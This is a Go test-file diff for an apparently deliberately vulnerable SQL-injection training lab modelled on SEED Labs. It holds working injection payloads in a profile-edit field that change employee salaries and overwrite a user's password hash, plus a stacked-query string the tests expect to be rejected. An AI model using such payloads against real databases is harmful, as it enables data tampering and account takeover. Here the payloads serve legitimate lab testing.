@@ -142,11 +142,154 @@ func TestSecureOnly_OmitsAllVulnRoutes(t *testing.T) {
 	srv := newTestServer(t, true)
 	handler := srv.Routes()
 
-	for _, p := range []string{"/index.html", "/vuln/login", "/unsafe_home.php", "/vuln/home", "/logout.php"} {
+	for _, p := range []string{
+		"/index.html",
+		"/vuln/login",
+		"/unsafe_home.php",
+		"/vuln/home",
+		"/unsafe_edit_frontend.php",
+		"/vuln/profile/edit",
+		"/unsafe_edit_backend.php",
+		"/logout.php",
+	} {
 		rec := httptest.NewRecorder()
 		handler.ServeHTTP(rec, httptest.NewRequest(http.MethodGet, p, nil))
 		if rec.Code != http.StatusNotFound {
 			t.Errorf("--secure-only MUST omit %s (got %d, want 404)", p, rec.Code)
 		}
+	}
+}
+
+func vulnLoginHTTP(t *testing.T, handler http.Handler, user, pass string) *http.Cookie {
+	t.Helper()
+	q := url.Values{"username": {user}, "Password": {pass}}
+	req := httptest.NewRequest(http.MethodGet, "/unsafe_home.php?"+q.Encode(), nil)
+	rec := httptest.NewRecorder()
+	handler.ServeHTTP(rec, req)
+	if rec.Code != http.StatusOK {
+		t.Fatalf("vuln login for %s failed: code=%d", user, rec.Code)
+	}
+	sid := findRespCookie(rec, auth.VulnCookieName)
+	if sid == nil {
+		t.Fatalf("expected %s cookie for %s", auth.VulnCookieName, user)
+	}
+	return sid
+}
+
+func TestVulnProfileEdit_AT31_AT32_AT33_AndLabReset(t *testing.T) {
+	srv := newTestServer(t, false)
+	handler := srv.Routes()
+
+	// Unauthenticated access to edit pages redirects to /index.html.
+	for _, p := range []string{"/unsafe_edit_frontend.php", "/unsafe_edit_backend.php"} {
+		rec := httptest.NewRecorder()
+		handler.ServeHTTP(rec, httptest.NewRequest(http.MethodGet, p, nil))
+		if rec.Code != http.StatusFound || rec.Header().Get("Location") != "/index.html" {
+			t.Fatalf("expected redirect for unauthenticated %s, got %d", p, rec.Code)
+		}
+	}
+
+	// Log in as Alice and load the edit form.
+	aliceSID := vulnLoginHTTP(t, handler, "Alice", "seedalice")
+	formReq := httptest.NewRequest(http.MethodGet, "/unsafe_edit_frontend.php", nil)
+	formReq.AddCookie(aliceSID)
+	formRec := httptest.NewRecorder()
+	handler.ServeHTTP(formRec, formReq)
+	if formRec.Code != http.StatusOK || !strings.Contains(formRec.Body.String(), "unsafe_edit_backend.php") {
+		t.Fatalf("GET /unsafe_edit_frontend.php failed: code=%d", formRec.Code)
+	}
+
+	// AT-3.1 via POST /unsafe_edit_backend.php.
+	rec31 := postForm(handler, "/unsafe_edit_backend.php", url.Values{
+		"NickName":    {`AliceNew', Salary=100000 WHERE Name='Alice' #`},
+		"Email":       {"alice@seed.test"},
+		"Address":     {"100 Lab Way"},
+		"PhoneNumber": {"555-0101"},
+	}, aliceSID)
+	if rec31.Code != http.StatusFound || rec31.Header().Get("Location") != "/unsafe_home.php" {
+		t.Fatalf("AT-3.1 expected 302 to /unsafe_home.php, got %d", rec31.Code)
+	}
+
+	// AT-3.2 via GET /unsafe_edit_backend.php (verifies GET method works too!).
+	q32 := url.Values{
+		"NickName":    {`BobyPoor', Salary=1 WHERE Name='Boby' #`},
+		"Email":       {"alice@seed.test"},
+		"Address":     {"100 Lab Way"},
+		"PhoneNumber": {"555-0101"},
+	}
+	req32 := httptest.NewRequest(http.MethodGet, "/unsafe_edit_backend.php?"+q32.Encode(), nil)
+	req32.AddCookie(aliceSID)
+	rec32 := httptest.NewRecorder()
+	handler.ServeHTTP(rec32, req32)
+	if rec32.Code != http.StatusFound {
+		t.Fatalf("AT-3.2 GET expected 302, got %d", rec32.Code)
+	}
+
+	// AT-3.3 Variant A via POST /vuln/profile/edit.
+	rec33 := postForm(handler, "/vuln/profile/edit", url.Values{
+		"NickName":    {`Hacked', Password=SHA1('newboby123') WHERE Name='Boby' #`},
+		"Email":       {"alice@seed.test"},
+		"Address":     {"100 Lab Way"},
+		"PhoneNumber": {"555-0101"},
+	}, aliceSID)
+	if rec33.Code != http.StatusFound {
+		t.Fatalf("AT-3.3 expected 302, got %d", rec33.Code)
+	}
+
+	// Verify mutated state via Boby login with new password showing Salary $1.
+	bobySID := vulnLoginHTTP(t, handler, "Boby", "newboby123")
+	bobyReq := httptest.NewRequest(http.MethodGet, "/unsafe_home.php", nil)
+	bobyReq.AddCookie(bobySID)
+	bobyRec := httptest.NewRecorder()
+	handler.ServeHTTP(bobyRec, bobyReq)
+	if !strings.Contains(bobyRec.Body.String(), "$1") {
+		t.Fatalf("expected Boby's dashboard to show salary $1 after AT-3.2/3.3")
+	}
+
+	// Stacked query on /unsafe_edit_backend.php rejected with 400.
+	stackRec := postForm(handler, "/unsafe_edit_backend.php", url.Values{
+		"NickName": {`x'; UPDATE credential SET Salary=99999 WHERE Name='Ryan'; #`},
+	}, aliceSID)
+	if stackRec.Code != http.StatusBadRequest {
+		t.Fatalf("expected 400 for stacked query on profile edit, got %d", stackRec.Code)
+	}
+
+	// POST /lab/reset without CSRF must fail with 403.
+	noCSRFReset := postForm(handler, "/lab/reset", url.Values{})
+	if noCSRFReset.Code != http.StatusForbidden {
+		t.Fatalf("POST /lab/reset without CSRF expected 403, got %d", noCSRFReset.Code)
+	}
+
+	// POST /lab/reset with valid CSRF restores all 6 rows and clears all sessions.
+	csrfCookie, token := getCSRFTokenFromCookie(t, handler, "/")
+	resetRec := postForm(handler, "/lab/reset", url.Values{"csrf_token": {token}}, csrfCookie, aliceSID)
+	if resetRec.Code != http.StatusFound || resetRec.Header().Get("Location") != "/?reset=1" {
+		t.Fatalf("POST /lab/reset failed: code=%d loc=%q", resetRec.Code, resetRec.Header().Get("Location"))
+	}
+
+	// Verify sessions cleared (Alice's old cookie now redirects to login).
+	afterReq := httptest.NewRequest(http.MethodGet, "/unsafe_home.php", nil)
+	afterReq.AddCookie(aliceSID)
+	afterRec := httptest.NewRecorder()
+	handler.ServeHTTP(afterRec, afterReq)
+	if afterRec.Code != http.StatusFound || afterRec.Header().Get("Location") != "/index.html" {
+		t.Fatalf("expected old vuln session cleared by /lab/reset, got %d", afterRec.Code)
+	}
+
+	// Verify database values restored to canonical SEED baseline.
+	var aliceSalary, bobySalary int
+	_ = srv.db.QueryRowContext(context.Background(), "SELECT Salary FROM credential WHERE Name='Alice'").Scan(&aliceSalary)
+	_ = srv.db.QueryRowContext(context.Background(), "SELECT Salary FROM credential WHERE Name='Boby'").Scan(&bobySalary)
+	if aliceSalary != 20000 || bobySalary != 30000 {
+		t.Fatalf("expected salaries restored after reset, got Alice=%d Boby=%d", aliceSalary, bobySalary)
+	}
+	// Boby's original password works again.
+	vulnLoginHTTP(t, handler, "Boby", "seedboby")
+
+	// Home page displays reset confirmation banner.
+	homeRec := httptest.NewRecorder()
+	handler.ServeHTTP(homeRec, httptest.NewRequest(http.MethodGet, "/?reset=1", nil))
+	if !strings.Contains(homeRec.Body.String(), "Database reset to the 6 canonical SEED Labs employee records") {
+		t.Errorf("expected reset confirmation notice on /?reset=1")
 	}
 }
